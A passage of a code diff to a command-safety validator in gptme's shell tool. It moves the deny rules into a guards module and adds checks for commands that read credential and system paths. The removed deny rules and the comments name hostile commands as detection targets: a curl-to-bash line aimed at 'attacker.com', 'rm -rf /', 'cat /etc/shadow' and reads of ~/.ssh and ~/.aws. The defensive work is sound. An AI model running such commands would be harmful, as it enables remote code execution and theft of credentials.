@@ -14,8 +14,82 @@ import tempfile
 from pathlib import Path
 from typing import TYPE_CHECKING
 
+from ..guards.denylist import (
+    _HINT_EXPANDED_PATH as _HINT_EXPANDED_PATH,
+)
+from ..guards.denylist import (
+    _HINT_NO_PROGRAM as _HINT_NO_PROGRAM,
+)
+from ..guards.denylist import (
+    _HINT_SAVE_TO_FILE as _HINT_SAVE_TO_FILE,
+)
+from ..guards.denylist import (
+    _HINT_UNKNOWN_OPTION as _HINT_UNKNOWN_OPTION,
+)
+from ..guards.denylist import (
+    _HINT_UNPARSED as _HINT_UNPARSED,
+)
+from ..guards.denylist import (
+    _INTERPRETER_ARGS as _INTERPRETER_ARGS,
+)
+from ..guards.denylist import (
+    _INTERPRETER_PIPE_RE as _INTERPRETER_PIPE_RE,
+)
+from ..guards.denylist import (
+    _OPERATOR_CHARS as _OPERATOR_CHARS,
+)
+from ..guards.denylist import (
+    _PIPE_REASON as _PIPE_REASON,
+)
+from ..guards.denylist import (
+    _interpreter_args as _interpreter_args,
+)
+from ..guards.denylist import (
+    _interpreter_pipe_problem as _interpreter_pipe_problem,
+)
+from ..guards.denylist import (
+    _InterpreterArgs as _InterpreterArgs,
+)
+from ..guards.denylist import (
+    _is_plain_path as _is_plain_path,
+)
+from ..guards.denylist import (
+    _script_path_problem as _script_path_problem,
+)
+from ..guards.denylist import (
+    deny_groups as deny_groups,
+)
+from ..guards.denylist import (
+    is_denylisted as is_denylisted,
+)
+from ..guards.secret_path import (
+    _SECRET_HOME_DIRS,
+    GPTME_LOGIN_DIRS,
+    GPTME_LOGIN_FILES,
+    _agent_credential_files,
+)
 from ..util.context import md_codeblock
-from .shell_flags import flags_permitted
+from .shell_flags import (
+    PERMITTED_FLAGS,
+    _check_flag_token,
+    _split_lines,
+    flags_permitted,
+)
+from .shell_heredoc import (
+    _ANSI_C,
+    _COMMENT,
+    _DOUBLE,
+    _SINGLE,
+    _UNQUOTED,
+    _blank_heredoc_bodies,
+    _blank_heredoc_headers,
+    _find_heredoc_regions,
+    _find_quotes,
+    _has_multiple_heredoc_openers,
+    _is_in_quoted_region,
+    _shell_context,
+    _skip_line_continuations,
+)
 
 if TYPE_CHECKING:
     from .base import ToolUse
@@ -24,7 +98,7 @@ logger = logging.getLogger(__name__)
 
 # Sensitive path prefixes — commands reading these should require confirmation
 # even when the command itself is in the allowlist (e.g. `cat /etc/shadow`).
-# Note: home-relative paths (~/.ssh etc.) are covered by _SENSITIVE_HOME_DIRS below.
+# Note: home-relative paths (~/.ssh etc.) are covered by _credential_locations() below.
 _SENSITIVE_PATH_PREFIXES = (
     "/etc/",
     "/root/",
@@ -33,24 +107,30 @@ _SENSITIVE_PATH_PREFIXES = (
     "/boot/",
 )
 
-# Home-relative directories that contain credentials/secrets.
-# Matched against tokens starting with "~/", e.g. "~/.ssh/id_rsa".
-_SENSITIVE_HOME_DIRS = (
-    "~/.ssh",
-    "~/.aws",
-    "~/.gnupg",
-    "~/.pgp",
-    "~/.kube",
-    "~/.docker",
-    "~/.config/gcloud",
-    "~/.azure",
-    "~/.netrc",
-    "~/.npmrc",
-    "~/.pypirc",
-    "~/.git-credentials",
-    "~/.config/gptme/config.toml",
-    "~/.config/gptme/config.local.toml",
-)
+
+def _credential_locations() -> list[str]:
+    """Credential files and directories, from the secret-path guard.
+
+    Listing gptme's config folder itself is fine here: only the logins in it are
+    secret.
+    """
+    known = (*_SECRET_HOME_DIRS, *_agent_credential_files())
+    folders = {location for location in known if location.endswith("/gptme")}
+    # The folder may link to one with another name.
+    folders |= {os.path.realpath(os.path.expanduser(folder)) for folder in folders}
+    locations: list[str] = []
+    for location in known:
+        if location in folders:
+            names = (*GPTME_LOGIN_FILES, *GPTME_LOGIN_DIRS)
+            locations.extend(f"{location}/{name}" for name in names)
+        else:
+            locations.append(location)
+    return locations
+
+
+# Without the folder name: ``~/.config/gptme`` may link to a folder called something else.
+_LOGIN_FILE_ENDINGS = tuple(f"/{name}" for name in GPTME_LOGIN_FILES)
+
 
 # Commands that are safe to auto-approve without user confirmation
 allowlist_commands = [
@@ -76,73 +156,6 @@ allowlist_commands = [
     "tree",
     "du",
     "df",
-]
-
-# Commands that should be denied without user confirmation due to their dangerous nature
-# Define deny groups with shared reasons
-deny_groups = [
-    (
-        [
-            # Token boundary includes shell separators and `)` so
-            # `git add -A; ...` and `(git add -A)` still match. Quoted
-            # `)` is data, not a delimiter — `is_denylisted()` skips it.
-            # `-a` must be the first short-option letter so `-am` is
-            # denied but `-ma` / `-mabc` (message values) are not.
-            r"git\s+add\s+\.(?:\s|$|[;&|)])",  # Match 'git add .' but not '.gitignore'
-            r"git\s+add\s+-A(?:\s|$|[;&|)])",
-            r"git\s+add\s+--all(?:\s|$|[;&|)])",
-            r"git\s+commit\s+-a[a-zA-Z]*(?:\s|$|[;&|)])",  # -a / -am, not -ma / --amend
-            r"git\s+commit\s+--all(?:\s|$|[;&|)])",
-        ],
-        "Instead of bulk git operations, use selective commands: `git add <specific-files>` to stage only intended files, then `git commit`.",
-    ),
-    (
-        [
-            r"git\s+reset\s+--hard",
-            r"git\s+clean\s+-[fFdDxX]+",
-            r"git\s+push\s+(-f|--force)(?!-)",  # Allow --force-with-lease
-            r"git\s+reflog\s+expire",
-            r"git\s+filter-branch",
-        ],
-        "Destructive git operations are blocked. Use safer alternatives: `git stash` to save changes, `git reset --soft` to uncommit without losing changes, `git push --force-with-lease` for safer force pushes.",
-    ),
-    (
-        [
-            # Root-equivalent operand: `/`, `/./`, `/..`, `//`, `/*`, `'/'`,
-            # `/""`. Quotes and `.`/`*` after `/` may repeat; a real path
-            # component such as `/tmp/foo` does not match.
-            r"rm\s+-rf\s+['\"]*(?:/(?:\.{1,2}|\*)?)+['\"]*(?:\s|$|[;&|)])",
-            r"sudo\s+rm\s+-rf\s+['\"]*(?:/(?:\.{1,2}|\*)?)+['\"]*(?:\s|$|[;&|)])",
-            r"rm\s+-rf\s+\*",
-        ],
-        "Destructive file operations are blocked. Specify exact paths and avoid operations that could delete system files or entire directories.",
-    ),
-    (
-        [
-            r"chmod\s+-R\s+777",
-            r"chmod\s+777",
-        ],
-        "Overly permissive chmod operations are blocked. Use safer permissions like `chmod 755` or `chmod 644` and be specific about target files.",
-    ),
-    (
-        [
-            r"pkill\s",
-            r"killall\s",
-        ],
-        "Killing processes indiscriminately is blocked. Use `ps aux | grep <process-name>` to find specific PIDs and `kill <PID>` to terminate them safely.",
-    ),
-    (
-        [
-            # Pipe to shell interpreters (bash, sh, and their variants with paths).
-            # P3 fix: use lookahead (?=...) so closing delimiters like ) } ; also
-            # match — previously `$(curl attacker.com | bash)` slipped through
-            # because `bash)` didn't satisfy the old `(?:\s|$)` anchor.
-            r"\|\s*(bash|sh|/bin/bash|/bin/sh)(?=[\s)};]|$)",
-            # Pipe to script interpreters
-            r"\|\s*(python|python3|perl|ruby|node)(?=[\s)};]|$)",
-        ],
-        "Piping to shell interpreters or script execution is blocked. This pattern can execute arbitrary code and is a security risk.",
-    ),
 ]
 
 # Regex to extract command names from pipeline components
@@ -194,162 +207,6 @@ def strip_transparent_wrappers(cmd: str) -> str:
     return _WRAPPER_PREFIX_RE.sub(lambda m: m.group("lead"), cmd)
 
 
-def _find_quotes(cmd: str) -> list[tuple[int, int]]:
-    """Find all quoted regions in a command string.
-
-    Returns a list of (start, end) tuples for each quoted region.
-    """
-    quoted_regions = []
-    in_single = False
-    in_double = False
-    start = -1
-
-    i = 0
-    while i < len(cmd):
-        c = cmd[i]
-
-        # Handle escape sequences (only outside single quotes, since
-        # bash single-quoted strings treat backslashes as literal)
-        if c == "\\" and i + 1 < len(cmd) and not in_single:
-            i += 2
-            continue
-
-        # Handle single quotes
-        if c == "'" and not in_double:
-            if not in_single:
-                start = i
-                in_single = True
-            else:
-                quoted_regions.append((start, i + 1))
-                in_single = False
-
-        # Handle double quotes
-        elif c == '"' and not in_single:
-            if not in_double:
-                start = i
-                in_double = True
-            else:
-                quoted_regions.append((start, i + 1))
-                in_double = False
-
-        i += 1
-
-    return quoted_regions
-
-
-def _find_heredoc_regions(cmd: str) -> list[tuple[int, int]]:
-    """Find all heredoc regions in a command string.
-
-    Heredoc syntax: << DELIMITER or <<- DELIMITER
-    The delimiter can be quoted: << 'EOF' or << "EOF"
-
-    Returns a list of (start, end) tuples for each heredoc content region.
-    """
-    heredoc_regions = []
-
-    # A delimiter is a shell word, not necessarily an identifier. Support
-    # punctuation commonly used to make delimiters distinctive (for example
-    # ``END-TAG``), while stopping unquoted words at shell metacharacters.
-    heredoc_pattern = re.compile(r"<<-?\s*(?:\"([^\"\n]+)\"|'([^'\n]+)'|([^\s;&|<>]+))")
-
-    quoted_regions = _find_quotes(cmd)
-
-    for match in heredoc_pattern.finditer(cmd):
-        # Quoted or escaped ``<<`` text is inert to the shell and must not hide
-        # later lines from command validation.
-        if _is_in_quoted_region(match.start(), quoted_regions):
-            continue
-        backslashes = 0
-        pos = match.start() - 1
-        while pos >= 0 and cmd[pos] == "\\":
-            backslashes += 1
-            pos -= 1
-        if backslashes % 2:
-            continue
-
-        # A comment begins at an unquoted ``#`` at the start of a shell word.
-        # Besides whitespace, a shell control operator starts a new word, so
-        # ``;#`` and ``|#`` begin comments too. Markers inside a comment are
-        # inert and must not hide later executable lines from validation.
-        line_start = cmd.rfind("\n", 0, match.start()) + 1
-        prefix = cmd[line_start : match.start()]
-        prefix_quotes = _find_quotes(prefix)
-        if any(
-            char == "#"
-            and (i == 0 or prefix[i - 1].isspace() or prefix[i - 1] in ";&|")
-            and not _is_in_quoted_region(i, prefix_quotes)
-            for i, char in enumerate(prefix)
-        ):
-            continue
-
-        delimiter = next(group for group in match.groups() if group is not None)
-
-        # Find where the content starts (after the first newline after the marker)
-        search_start = match.end()
-        newline_idx = cmd.find("\n", search_start)
-        if newline_idx == -1:
-            continue  # No content
-
-        content_start = newline_idx + 1
-
-        # Find the line with just the delimiter
-        pos = content_start
-        while True:
-            newline_idx = cmd.find("\n", pos)
-            if newline_idx == -1:
-                # Check if remaining text is the delimiter. Include the
-                # delimiter itself in the safe region: it is shell syntax, not
-                # a command following the heredoc.
-                if cmd[pos:].strip() == delimiter:
-                    heredoc_regions.append((content_start, len(cmd)))
-                break
-
-            # Check if the line from pos to newline_idx is just the delimiter.
-            # Include the terminator line but preserve its newline, so a real
-            # command on the following line remains independently visible.
-            line = cmd[pos:newline_idx]
-            if line.strip() == delimiter:
-                heredoc_regions.append((content_start, newline_idx))
-                break
-
-            pos = newline_idx + 1
-
-    return heredoc_regions
-
-
-def _is_in_quoted_region(pos: int, quoted_regions: list[tuple[int, int]]) -> bool:
-    """Check if a position is within any quoted region."""
-    return any(start <= pos < end for start, end in quoted_regions)
-
-
-def _find_first_unquoted_pipe(command: str) -> int | None:
-    """Find the position of the first pipe operator that's not in quotes.
-
-    Returns None if no unquoted pipe is found.
-    Skips logical OR operators (||).
-    """
-    quoted_regions = _find_quotes(command)
-
-    pos = 0
-    while True:
-        pipe_pos = command.find("|", pos)
-        if pipe_pos == -1:
-            return None
-
-        # Check if this pipe is inside quotes
-        if not _is_in_quoted_region(pipe_pos, quoted_regions):
-            # Check if this is part of || (logical OR)
-            if pipe_pos + 1 < len(command) and command[pipe_pos + 1] == "|":
-                # Skip the || operator
-                pos = pipe_pos + 2
-                continue
-
-            return pipe_pos
-
-        # Try next pipe
-        pos = pipe_pos + 1
-
-
 def _has_file_redirection(cmd: str) -> bool:
     """Check if command contains file output redirection (> or >>).
 
@@ -383,6 +240,675 @@ def _has_file_redirection(cmd: str) -> bool:
     return False
 
 
+def _attached_option_value(name: str, token: str) -> str | None:
+    """Return the value an option carries in the same word, if any.
+
+    ``grep --file=/etc/shadow`` and ``grep -f/etc/shadow`` make the program
+    read the path exactly as ``grep -f /etc/shadow`` does, but the path is not
+    a token of its own, so a whole-token scan never sees it.
+    """
+    if not token.startswith("-"):
+        return None
+    if token.startswith("--"):
+        _name, sep, value = token.partition("=")
+        return value if sep and value else None
+    spec = PERMITTED_FLAGS.get(name)
+    if spec is None or not spec.bundling or spec.any_flag:
+        return None
+    for index, char in enumerate(token[1:], 1):
+        if char in spec.short:
+            continue
+        if char in spec.short_value:
+            value = token[index + 1 :]
+            # A slash used as a delimiter is not a root-directory read.
+            if value == "/" and (name, char) in (("cut", "d"), ("sort", "t")):
+                return None
+            return value or None
+        break
+    return None
+
+
+def _split_search_args(name: str, args: list[str]) -> tuple[list[str], set[int]]:
+    """Split a command's arguments into path operands and search-pattern slots.
+
+    Reuse the permitted-flag grammar rather than guessing that every non-dash
+    token is a path. Unknown flags are rejected by flags_permitted() later.
+    The second result holds the *indices into* ``args`` of the words grep/rg/ag
+    match as a regex: the first operand, or the separate value of
+    ``-e``/``--regexp``. They are positions, not spellings, so a file operand
+    that repeats the pattern's text is not mistaken for it.
+    """
+    spec = PERMITTED_FLAGS[name]
+    operands: list[str] = []
+    operand_indices: list[int] = []
+    patterns: set[int] = set()
+    pattern_option = False
+    end_options = False
+    index = 0
+    while index < len(args):
+        token = args[index]
+        index += 1
+        if token == "--" and not end_options:
+            end_options = True
+            continue
+        if not end_options and token.startswith("-") and token != "-":
+            if name == "find" and token not in (
+                "-H",
+                "-L",
+                "-P",
+                "-O0",
+                "-O1",
+                "-O2",
+                "-O3",
+                "-D",
+            ):
+                break  # Everything after the starting paths is an expression.
+            option = token.partition("=")[0]
+            is_regexp = False
+            if name in ("grep", "rg", "ag"):
+                if option in (
+                    "--regexp",
+                    "--file",
+                    "--files",
+                ):
+                    pattern_option = True
+                    is_regexp = option == "--regexp"
+                elif not token.startswith("--"):
+                    for char in token[1:]:
+                        if char in spec.short_value:
+                            pattern_option |= char in "ef"
+                            is_regexp = char == "e"
+                            break
+            _permitted, consumes_next = _check_flag_token(token, spec)
+            if name == "ag" and consumes_next:
+                # ag's long context options accept only an attached value;
+                # short -A/-B/-C give a nonnumeric next word back as the regex.
+                if token.startswith("--"):
+                    if option in ("--after", "--before", "--context"):
+                        consumes_next = False
+                else:
+                    value_flag = next(
+                        (char for char in token[1:] if char in spec.short_value), ""
+                    )
+                    if value_flag in ("A", "B", "C"):
+                        consumes_next = (
+                            index < len(args)
+                            and args[index].isascii()
+                            and args[index].isdigit()
+                        )
+            if is_regexp and consumes_next and index < len(args):
+                patterns.add(index)
+            if consumes_next:
+                index += 1
+            continue
+        if name == "find" and token in ("(", "!", ")"):
+            break
+        operands.append(token)
+        operand_indices.append(index - 1)
+    if name in ("grep", "rg", "ag") and not pattern_option and operands:
+        operands.pop(0)
+        patterns.add(operand_indices[0])
+    return operands, patterns
+
+
+def _recursive_roots(name: str, args: list[str]) -> list[str]:
+    """Directory operands, excluding option values and the search pattern."""
+    return _split_search_args(name, args)[0] or ["."]
+
+
+# Allowlisted readers that walk a directory tree. Pointing one at a directory
+# that *contains* a credential location reads (or lists) that location without
+# the argument ever naming it, e.g. ``grep -r AWS_SECRET ~``.
+_ALWAYS_RECURSIVE = frozenset({"find", "rg", "ag", "du", "tree"})
+
+
+def _is_recursive_reader(name: str, args: list[str]) -> bool:
+    """Whether this allowlisted command recurses into its directory operands.
+
+    GNU tools accept unambiguous abbreviations of long options and of the
+    ``grep --directories`` action, so prefixes count as the full spelling.
+    """
+    if name in _ALWAYS_RECURSIVE:
+        return True
+    if name not in ("grep", "ls"):
+        return False
+    # (full spelling, shortest prefix that selects it)
+    long_flags = [("--recursive", "--rec")]
+    if name == "grep":
+        long_flags.append(("--dereference-recursive", "--der"))
+    letters = "rR" if name == "grep" else "R"
+    for i, arg in enumerate(args):
+        if arg == "--":
+            break
+        following = args[i + 1] if i + 1 < len(args) else ""
+        action = ""
+        if arg.startswith("--"):
+            option, sep, value = arg.partition("=")
+            if any(
+                full.startswith(option) and option.startswith(short)
+                for full, short in long_flags
+            ):
+                return True
+            if (
+                name == "grep"
+                and option.startswith("--di")
+                and "--directories".startswith(option)
+            ):
+                action = value if sep else following
+        elif arg.startswith("-"):
+            for offset, char in enumerate(arg[1:], 1):
+                if char in letters:
+                    return True
+                if char in PERMITTED_FLAGS[name].short_value:
+                    # Everything after a value-taking option is its value,
+                    # not more flags (``-dread``, ``-eR``).
+                    if name == "grep" and char == "d":
+                        action = arg[offset + 1 :] or following
+                    break
+        if action and "recurse".startswith(action):
+            return True
+    return False
+
+
+def _sensitive_locations() -> list[str]:
+    """Absolute spellings of every sensitive location, for containment checks."""
+    home = os.path.expanduser("~")
+    return [
+        *(
+            home + entry[1:] if entry.startswith("~") else entry
+            for entry in _credential_locations()
+        ),
+        *(prefix.rstrip("/") for prefix in _SENSITIVE_PATH_PREFIXES),
+    ]
+
+
+def _contains_sensitive_location(token: str, cwd: Path | None) -> bool:
+    """Whether a directory operand is, or is an ancestor of, a sensitive location.
+
+    Used for recursive readers only: ``grep -r x ~`` reads ``~/.ssh`` although
+    no argument names it. Spellings whose target cannot be known statically
+    (``~user``, ``$VAR``) count as containing one.
+    """
+    home = os.path.expanduser("~")
+    path: str | None = None
+    if token == "~" or token.startswith("~/"):
+        path = home + token[1:]
+    elif token.startswith("~"):
+        return True
+    else:
+        for var in ("${HOME}", "$HOME"):
+            if token == var or token.startswith(var + "/"):
+                path = home + token[len(var) :]
+                break
+        else:
+            if re.match(r"^\$\{?[A-Za-z_]", token):
+                return True
+            if token.startswith("/"):
+                path = token
+            elif cwd is not None:
+                # Lexical and resolved spellings, as in _token_is_sensitive().
+                bases = {Path(os.path.normpath(cwd.absolute())), cwd.resolve()}
+                return any(
+                    _contains_sensitive_location(str(base / token), None)
+                    for base in bases
+                )
+    if path is None:
+        return False
+    path = os.path.normpath(re.sub(r"^/+", "/", path))
+    if path == "/":
+        return True
+    # Resolve the operand itself, not just its cwd: home-link may point at ~.
+    paths = {path, os.path.realpath(path)}
+    locations = {
+        spelling
+        for location in _sensitive_locations()
+        for spelling in (location, os.path.realpath(location))
+    }
+    return any(
+        location == root or location.startswith(root.rstrip("/") + "/")
+        for root in paths
+        for location in locations
+    )
+
+
+def _cd_destinations(
+    args: list[str], cwds: list[Path | None]
+) -> list[Path | None] | None:
+    """Directories a ``cd`` with these arguments can move the shell to.
+
+    Returns None when the destination cannot be determined statically
+    (``cd -``, ``cd $VAR``, ``cd ~user``, globs, or a relative target subject
+    to the persistent shell's unknown ``CDPATH``).
+    """
+    operands = list(args)
+    while operands and re.fullmatch(r"-[LPe@]+", operands[0]):
+        operands.pop(0)
+    if operands and operands[0] == "--":
+        operands.pop(0)
+    home = os.path.expanduser("~")
+    if not operands:
+        return [Path(home)]
+    target = operands[0]
+    if target == "-" or any(char in target for char in "*?[{`" + _UNKNOWN_VALUE):
+        return None
+    if target == "~" or target.startswith("~/"):
+        target = home + target[1:]
+    elif target.startswith("~"):
+        return None
+    else:
+        for var in ("${HOME}", "$HOME"):
+            if target == var or target.startswith(var + "/"):
+                target = home + target[len(var) :]
+                break
+    if "$" in target:
+        return None
+    if target.startswith("/"):
+        return [Path(os.path.normpath(re.sub(r"^/+", "/", target)))]
+    # The persistent bash shell may have changed CDPATH without changing
+    # Python's environment. Only ./ and ../ spellings bypass CDPATH reliably.
+    if not target.startswith(("./", "../")):
+        return None
+    destinations: list[Path | None] = []
+    for cwd in cwds:
+        if cwd is None:
+            destinations.append(None)
+        else:
+            destinations.extend(
+                Path(os.path.normpath(base / target))
+                for base in (cwd.absolute(), cwd.resolve())
+            )
+    return destinations
+
+
+def _input_redirections(cmd: str) -> tuple[str, list[str]]:
+    """Separate input-redirection targets from the program's argument words.
+
+    Work on the quoted source so a literal ``'<'`` remains an argument. Keep
+    targets separately for sensitive-path checks, including redirects before
+    the command name or between an option and its value.
+    """
+    regions = _find_quotes(cmd)
+    targets: list[str] = []
+    chars = list(cmd)
+    # Shell words can concatenate quoted, escaped and unquoted fragments.
+    word = re.compile(r"""(?:[^\s<>;&|()'"\\]|\\.|'[^']*'|"(?:\\.|[^"\\])*")+""")
+    index = 0
+    while index < len(cmd):
+        if cmd[index] == "\\" and not _is_in_quoted_region(index, regions):
+            index += 2
+            continue
+        if cmd[index] != "<" or _is_in_quoted_region(index, regions):
+            index += 1
+            continue
+        start = index
+        # An immediately adjacent, unquoted number is a file descriptor, not
+        # an operand (``0<file``); a spaced number remains a real argument.
+        while start > 0 and cmd[start - 1].isdigit():
+            start -= 1
+        if start > 0 and not cmd[start - 1].isspace():
+            start = index
+        index += 1
+        while index < len(cmd) and cmd[index] == "<":
+            index += 1
+        while index < len(cmd) and cmd[index].isspace():
+            index += 1
+        match = word.match(cmd, index)
+        if match is None:
+            # Invalid/unsupported syntax must not hide an implicit cwd read.
+            chars[start:index] = " " * (index - start)
+            continue
+        index = match.end()
+        targets.extend(shlex.split(match.group()))
+        chars[start:index] = " " * (index - start)
+    return "".join(chars), targets
+
+
+def _quoted_words(piece: str, count: int) -> list[bool]:
+    """Per word of ``piece``: whether it is a single fully quoted string.
+
+    Lex again without unquoting so the quote characters stay visible. A word
+    like ``'TODO.*'`` is passed to the program verbatim; ``.e*`` or ``.e'*'v``
+    are expanded or only partly protected, so they count as unquoted. If the
+    two lexings disagree on the word count, nothing counts as quoted.
+    """
+    lexer = shlex.shlex(piece, posix=False, punctuation_chars="><")
+    lexer.whitespace_split = True
+    lexer.commenters = ""
+    raw = list(lexer)
+    if len(raw) != count:
+        return [False] * count
+    return [
+        len(word) >= 2
+        and word[0] in "'\""
+        and word[-1] == word[0]
+        and word.count(word[0]) == 2
+        for word in raw
+    ]
+
+
+def _command_segments(
+    cmd: str,
+) -> list[tuple[list[str], list[str], list[bool]]]:
+    """Split a command into simple-command token lists.
+
+    Lines are split first (``shlex`` treats a newline as plain whitespace, so
+    ``cd ~`` and ``cat .ssh/id_rsa`` on two lines would otherwise merge), then
+    each line on list and pipeline operators. Input redirection targets are
+    returned separately: they are reads, but not program arguments. The third
+    element flags each token that was one fully quoted word: the shell does not
+    glob-expand it, so it reaches the program as written.
+    """
+    segments: list[tuple[list[str], list[str], list[bool]]] = []
+    for line in _split_lines(strip_transparent_wrappers(cmd)):
+        # Split before unquoting. shlex loses the distinction between a shell
+        # operator and quoted/escaped data such as the filename '()'.
+        regions = _find_quotes(line)
+        start = 0
+        index = 0
+        pieces: list[str] = []
+        while index < len(line):
+            if line[index] == "\\" and not _is_in_quoted_region(index, regions):
+                index += 2
+                continue
+            if line[index] in ";&|()" and not _is_in_quoted_region(index, regions):
+                pieces.append(line[start:index])
+                start = index + 1
+            index += 1
+        pieces.append(line[start:])
+        for piece in pieces:
+            try:
+                piece, targets = _input_redirections(piece)
+                lexer = shlex.shlex(piece, posix=True, punctuation_chars="><")
+                lexer.whitespace_split = True
+                lexer.commenters = ""
+                tokens = list(lexer)
+            except ValueError:
+                tokens = piece.split()
+                targets = []
+                quoted = [False] * len(tokens)
+            else:
+                try:
+                    quoted = _quoted_words(piece, len(tokens))
+                except ValueError:  # e.g. ``"\""``: only POSIX lexing accepts it
+                    quoted = [False] * len(tokens)
+            if tokens or targets:
+                segments.append((tokens, targets, quoted))
+    return segments
+
+
+# Commands that only report names or metadata: they never print file contents,
+# so the name/glob rule would turn ``ls .env``, ``stat .env`` or
+# ``echo "edit your .env"`` into needless prompts (maintainer review,
+# 2026-12-23). Path traversal and sensitive-directory checks still apply.
+_NAME_ONLY_COMMANDS = frozenset(
+    {"echo", "ls", "stat", "du", "tree", "which", "type", "cd"}
+)
+# Options that make ``tree`` or ``du`` read a file and print its lines, as entries
+# or in error messages. The exemption above does not hold when one is present.
+_CONTENT_PRINTING_OPTIONS = frozenset(
+    {
+        "--fromfile",
+        "--fromtabfile",
+        "--infofile",
+        "--hintro",
+        "--houtro",
+        "--files0-from",
+    }
+)
+
+
+def _only_reports_names(name: str, args: list[str]) -> bool:
+    return name in _NAME_ONLY_COMMANDS and not (
+        name in ("tree", "du")
+        and any(arg.partition("=")[0] in _CONTENT_PRINTING_OPTIONS for arg in args)
+    )
+
+
+def _token_is_sensitive(
+    token: str,
+    cwd: Path | None,
+    *,
+    is_pattern: bool = False,
+    skip_name_rule: bool = False,
+) -> bool:
+    """Whether one argument names a sensitive path, read from ``cwd``.
+
+    ``is_pattern`` marks a grep/rg/ag search pattern: ``TODO.*`` is a regex
+    there, not a glob that could expand to ``TODO.env``. ``skip_name_rule``
+    does the same for a metadata-only command whose arguments are never
+    printed as file contents.
+    """
+    if token and all(char in ";&|><()" for char in token):
+        return False
+    # Bare root directory — e.g. `find /` or `ls /`
+    if token == "/":
+        return True
+    # Secret file names wherever they live: ``cat .env``, ``head prod.env.local``,
+    # ``cat deploy/server.pem``. Same rule guardrails blocks on, so the two
+    # lists cannot drift apart again (guardrails had .env, this list did not).
+    from ..guards.secret_path import (  # local: avoids a cycle
+        _glob_may_name_secret,
+        _is_secret_basename,
+    )
+
+    last_component = token.rstrip("/").rsplit("/", 1)[-1]
+    # A search pattern is text for grep to match (``'\.env'``, ``'api.key'``),
+    # not a file it reads, so neither the name nor the glob rule applies.
+    if not (is_pattern or skip_name_rule) and (
+        _is_secret_basename(last_component) or _glob_may_name_secret(last_component)
+    ):
+        return True
+    # Path traversal that could escape to a sensitive directory.
+    # Catches both absolute traversal (e.g. /home/user/../../../etc/passwd)
+    # and relative traversal (e.g. ../../etc/passwd) — bash resolves the
+    # latter relative to the current working directory, which we cannot
+    # predict at validation time, so any `..` in a path is treated as
+    # potentially sensitive and requires explicit confirmation.
+    if ".." in token:
+        return True
+    # Shell pathname and brace expansion happen after validation. Literal
+    # tokens such as /e??/shadow or /{etc/shadow,tmp/file} can therefore
+    # become /etc/shadow at execution time. Require confirmation whenever
+    # a path-like argument contains expansion metacharacters; ordinary
+    # search patterns such as ``*.py`` remain eligible for auto-approval
+    # because they contain no path separator.
+    if "/" in token and any(char in token for char in "*?[{"):
+        return True
+    # Relative path arguments are interpreted from the persistent shell's
+    # effective cwd. Check both the lexical path (what bash uses after a
+    # ``cd`` through a symlink such as ``~/.config``) and the resolved one, so
+    # a confirmed ``cd ~/.ssh`` cannot make a later ``cat id_rsa``
+    # auto-approved, and neither can ``cd ~/.config/gptme && cat config.toml``.
+    if cwd is not None and token and not token.startswith(("/", "~", "$")):
+        bases = {Path(os.path.normpath(cwd.absolute())), cwd.resolve()}
+        for base in bases:
+            joined = str(base / token)
+            if any(char in token for char in "*?[{"):
+                # A slash-free glob expands inside ``base``: ``cat *`` from
+                # ``~/.ssh``, or ``cat conf*`` from ``~/.config/gptme``.
+                if _token_is_sensitive(base.as_posix(), None) or (
+                    _contains_sensitive_location(base.as_posix(), None)
+                ):
+                    return True
+            elif _token_is_sensitive(
+                joined, None, is_pattern=is_pattern, skip_name_rule=skip_name_rule
+            ):
+                return True
+        return False
+    # Sensitive directory prefixes (absolute paths). Collapse repeated
+    # leading slashes before normalizing no-op dot segments: POSIX permits
+    # normpath() to preserve exactly two leading slashes even though the
+    # shell resolves //etc and /./etc to /etc on our supported platforms.
+    abs_token = (
+        os.path.normpath(re.sub(r"^/+", "/", token)) if token.startswith("/") else token
+    )
+    home = os.path.expanduser("~")
+
+    # Sensitive home-relative credential directories.
+    # Normalize $HOME/... and ${HOME}/... to ~/... before matching so that
+    # shell-variable spellings (cat "$HOME/.ssh/id_rsa") are caught too.
+    # Use a boundary check (exact match or followed by "/") to avoid
+    # false-positives on sibling paths like ~/.sshrc or ~/.npmrc-public.
+    normalized = abs_token
+    if token.casefold() == home.casefold() or token.casefold().startswith(
+        home.casefold() + "/"
+    ):
+        normalized = "~" + token[len(home) :]
+    else:
+        for sub in ("${HOME}/", "$HOME/"):
+            if token.startswith(sub):
+                normalized = "~/" + token[len(sub) :]
+                break
+    # ~username/... spellings (e.g. ~root/.ssh/id_rsa) name another user's
+    # home dir; strip the username component and treat the rest as ~/...
+    # so the sensitive-dir boundary check below fires for those too.
+    if re.match(r"^~[^/]+/", normalized) and not normalized.startswith("~/"):
+        normalized = "~/" + re.sub(r"^~[^/]+/", "", normalized)
+    # Relative path arguments are interpreted from the persistent shell's
+    # effective cwd. Resolve lexical components here so a confirmed
+    # ``cd ~/.ssh`` cannot make a later ``cat id_rsa`` auto-approved.
+    if cwd is not None and not normalized.startswith(("/", "~")):
+        normalized = str(cwd.resolve() / normalized)
+        if normalized == home or normalized.startswith(home + "/"):
+            normalized = "~" + normalized[len(home) :]
+
+    # Collapse redundant separators so that $HOME//.ssh/id_rsa (→ ~//.ssh/id_rsa)
+    # still matches the ~/ prefix boundary after double-slash removal.
+    while "//" in normalized:
+        normalized = normalized.replace("//", "/")
+    # Remove no-op ./ segments (e.g. ~/./.ssh/id_rsa → ~/.ssh/id_rsa) that
+    # bash resolves at runtime but which bypass literal prefix matching.
+    while "/./" in normalized:
+        normalized = normalized.replace("/./", "/")
+    # Resolve parent-directory (..) segments within the home-relative path
+    # (e.g. ~/tmp/../.ssh/id_rsa → ~/.ssh/id_rsa).  Tokens with ".." are
+    # already caught by the path-traversal check above; this normpath pass
+    # ensures the prefix check below is also correct as belt-and-suspenders.
+    if ".." in normalized:
+        normalized = os.path.normpath(normalized)
+    # Normalize home variables before resolving paths, then check both system
+    # and credential locations. Resolve the protected locations too: ~/.ssh
+    # may link outside home, and macOS /etc links to /private/etc. Retain the
+    # literal spellings for case variants and paths that do not exist yet.
+    locations = {
+        spelling.rstrip("/").casefold()
+        for location in (*_SENSITIVE_PATH_PREFIXES, *_credential_locations())
+        for spelling in (location, _resolve_symlinks(location, home))
+    }
+    # Keep the lexical absolute spelling too, including expansion of ~/$HOME:
+    # a home symlink can otherwise erase a protected ancestor such as /root.
+    # Resolve the original spelling independently: case-folded home matching
+    # must not redirect resolution to a different path on case-sensitive hosts.
+    absolute = home + normalized[1:] if normalized.startswith("~") else normalized
+    for candidate in (
+        abs_token,
+        normalized,
